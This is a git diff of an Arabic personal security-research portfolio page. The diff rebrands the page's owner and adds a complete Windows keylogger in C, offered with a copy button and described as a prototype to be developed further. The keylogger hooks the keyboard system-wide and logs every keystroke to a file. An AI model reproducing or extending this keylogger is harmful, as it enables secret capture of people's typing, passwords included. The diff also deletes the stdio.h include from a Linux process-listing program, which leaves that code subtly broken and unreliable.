@@ -1,9 +1,10 @@
 <!DOCTYPE html>
+
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>خطاب | Research & Development</title>
+    <title>VEOMAD | Research & Development</title>
     <style>
         :root {
             --bg-dark: #020617;
@@ -109,7 +110,6 @@
             gap: 20px;
         }
 
-        /* تنسيق حاوية الكود مع زر النسخ */
         .code-container {
             position: relative;
             margin-bottom: 20px;
@@ -167,8 +167,8 @@
 
 <aside class="sidebar">
     <div class="profile-header">
-        <div class="khatab-logo">خ</div>
-        <h2 style="margin: 10px 0 5px; font-size: 1.2rem;">خطاب</h2>
+        <div class="khatab-logo">MAD</div>
+        <h2 style="margin: 10px 0 5px; font-size: 1.2rem;">VEOMAD</h2>
         <p style="color: var(--text-muted); font-size: 0.8rem;">Research & Dev</p>
     </div>
     <div class="nav-links">
@@ -186,8 +186,8 @@
     <div id="home" class="section active-section">
         <div class="glass-card">
             <span class="status-tag">بيان المهمة</span>
-            <h1>مرحباً بك في فضاء خطاب</h1>
-            <p>أنا <span class="highlight">خطاب</span>، محقق جنائي رقمي سابق، وحالياً طالب ملتزم بتعلم المزيد في مجال الأمن السيبراني. أركز على <span class="highlight">الهندسة العكسية، تحليل الفيروسات، وتطوير البرمجيات الخبيثة (مالوير)</span> لأغراض تعليمية وبحثية. أعرف لغات مثل C، Python، وأساسيات Assembly.</p>
+            <h1> VEOMAD مرحباً بك في فضاء </h1>
+            <p>أنا <span class="highlight">VEOMAD</span>، محقق جنائي رقمي سابق، وحالياً طالب ملتزم بتعلم المزيد في مجال الأمن السيبراني. أركز على <span class="highlight">الهندسة العكسية، تحليل الفيروسات، وتطوير البرمجيات الخبيثة (مالوير)</span> لأغراض تعليمية وبحثية. أعرف لغات مثل C، Python، وأساسيات Assembly.</p>
             <p>فلسفتي: "لفهم الحماية، يجب أن تدرس آليات الاختراق، ولفهم الاختراق، يجب أن تبني أدواتك الخاصة من الصفر".</p>
         </div>
     </div>
@@ -229,10 +229,76 @@
             <h2>💻 مختبر الأكواد (R&D)</h2>
             <p>أمثلة على أكوادي. اضغط على زر "نسخ" لحفظ الكود:</p>
 
+            <h3 class="highlight" style="font-size: 1rem; margin-bottom: 10px;">⌨️ راصد لوحة المفاتيح (Windows) - C</h3>
+            <div style="margin-bottom: 15px; font-size: 0.9rem; color: var(--text-muted);">
+                أداة بسيطة بلغة C تعتمد على نظام الـ Hooks في Windows لمراقبة مدخلات لوحة المفاتيح. 
+                تعمل الأداة على تسجيل الأحرف والرموز وحفظها في ملف <span class="highlight">log.txt</span> مع عرضها فورياً على الشاشة. 
+                هذا النموذج أولي للأغراض البحثية و <span class="highlight">سيتم تطويره في المستقبل</span> لدعم ميزات أكثر تقدماً.
+            </div>
+            <div class="code-container">
+                <button class="copy-btn" onclick="copyCode(this)">نسخ</button>
+                <div class="code-snippet"><code>#define _CRT_SECURE_NO_WARNINGS
+#include &lt;windows.h&gt;
+#include &lt;stdio.h&gt;
+
+LRESULT CALLBACK MyKeyboardHook(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode == HC_ACTION && wParam == WM_KEYDOWN) {
+        KBDLLHOOKSTRUCT* pKeyBoard = (KBDLLHOOKSTRUCT*)lParam;
+
+        FILE* file = fopen("log.txt", "a+");
+        DWORD vkCode = pKeyBoard->vkCode;
+
+        if (file) {
+            if (vkCode == VK_RETURN) {
+                fprintf(file, "\n");
+
+
+                printf("[ENTER]\n");
+            }
+            else if (vkCode == VK_SPACE) {
+                fprintf(file, " ");
+
+                printf(" ");
+            }
+            else if (vkCode == VK_BACK) {
+                fprintf(file, "[BACKSPACE]");
+
+                printf("[BACK]");
+            }
+            else if (vkCode >= 32 && vkCode <= 126) {
+
+                char key = (char)vkCode;
+
+                fprintf(file, "%c", key);
+
+                printf("%c", key);
+            }
+            
+            fclose(file);
+        }
+    }
+    return CallNextHookEx(NULL, nCode, wParam, lParam);
+}
+
+int main() {
+    printf("--- Keylogger Started ---\n");
+    printf("Type anything and it will appear as letters:\n\n");
+    HHOOK hHook = SetWindowsHookEx(WH_KEYBOARD_LL, MyKeyboardHook, NULL, 0);
+
+    MSG msg;
+    while (GetMessage(&msg, NULL, 0, 0)) {
+        TranslateMessage(&msg);
+        DispatchMessage(&msg);
+    }
+
+    return 0;
+}</code></div>
+            </div>
+
             <h3 class="highlight" style="font-size: 1rem; margin-bottom: 10px;">🛠️ مستخرج العمليات (Linux) - C</h3>
             <div class="code-container">
                 <button class="copy-btn" onclick="copyCode(this)">نسخ</button>
-                <div class="code-snippet"><code>#include &lt;stdio.h&gt;
+                <div class="code-snippet"><code>
 #include &lt;stdlib.h&gt;
 #include &lt;string.h&gt;
 #include &lt;dirent.h&gt;
@@ -258,14 +324,19 @@ int get_process_info(int pid, ProcessInfo *info) {
     char path[64];
     char line[512];
     FILE *fp;
+    
     info->pid = pid;
+    
     snprintf(path, sizeof(path), "/proc/%d/stat", pid);
     fp = fopen(path, "r");
     if (!fp) return -1;
+    
     if (fgets(line, sizeof(line), fp)) {
-        sscanf(line, "%d (%[^)]) %c %d", &info->pid, info->name, &info->state, &info->ppid);
+        sscanf(line, "%d (%[^)]) %c %d",
+               &info->pid, info->name, &info->state, &info->ppid);
     }
     fclose(fp);
+    
     snprintf(path, sizeof(path), "/proc/%d/statm", pid);
     fp = fopen(path, "r");
     if (fp) {
@@ -274,6 +345,7 @@ int get_process_info(int pid, ProcessInfo *info) {
         info->memory_kb = pages * 4; 
         fclose(fp);
     }
+    
     return 0;
 }
 
@@ -281,17 +353,29 @@ int main() {
     DIR *dir;
     struct dirent *entry;
     ProcessInfo info;
-    printf("\n%-8s %-20s %-6s %-8s %s\n", "PID", "NAME", "STATE", "PPID", "MEMORY(KB)");
+    
+    printf("\n%-8s %-20s %-6s %-8s %s\n", 
+           "PID", "NAME", "STATE", "PPID", "MEMORY(KB)");
+    printf("%-8s %-20s %-6s %-8s %s\n",
+           "---", "----", "-----", "----", "----------");
+    
     dir = opendir("/proc");
-    if (!dir) return 1;
+    if (!dir) {
+        perror("Cannot open /proc");
+        return 1;
+    }
+    
     while ((entry = readdir(dir)) != NULL) {
         if (is_numeric(entry->d_name)) {
             int pid = atoi(entry->d_name);
             if (get_process_info(pid, &info) == 0) {
-                printf("%-8d %-20s %-6c %-8d %ld\n", info.pid, info.name, info.state, info.ppid, info.memory_kb);
+                printf("%-8d %-20s %-6c %-8d %ld\n",
+                       info.pid, info.name, info.state, 
+                       info.ppid, info.memory_kb);
             }
         }
     }
+    
     closedir(dir);
     return 0;
 }</code></div>
@@ -317,7 +401,7 @@ void detect_debug() {
 
     <div id="contact" class="section">
         <div class="glass-card" style="text-align: center;">
-            <h2>📧 تواصل مع خطاب</h2>
+            <h2>📧VEOMAD تواصل مع </h2>
             <a href="mailto:lkok6448@gmail.com" style="background: var(--accent); color: #000; padding: 15px 40px; border-radius: 12px; text-decoration: none; font-weight: bold; display: inline-block;">lkok6448@gmail.com</a>
         </div>
     </div>
@@ -325,7 +409,6 @@ void detect_debug() {
 </main>
 
 <script>
-    // وظيفة التنقل بين الأقسام
     function showTab(btn, tabId) {
         document.querySelectorAll('.section').forEach(s => s.classList.remove('active-section'));
         document.querySelectorAll('.nav-btn').forEach(b => b.classList.remove('active'));
@@ -333,7 +416,6 @@ void detect_debug() {
         btn.classList.add('active');
     }
 
-    // وظيفة نسخ الكود
     function copyCode(button) {
         const codeElement = button.nextElementSibling.querySelector('code');
         const textArea = document.createElement('textarea');
@@ -343,10 +425,9 @@ void detect_debug() {
         document.execCommand('copy');
         document.body.removeChild(textArea);
 
-        // تغيير نص الزر مؤقتاً للتأكيد
         const originalText = button.innerText;
         button.innerText = 'تم النسخ!';
-        button.style.background = '#22c55e'; // لون أخضر
+        button.style.background = '#22c55e';
         button.style.color = '#fff';
 
         setTimeout(() => {
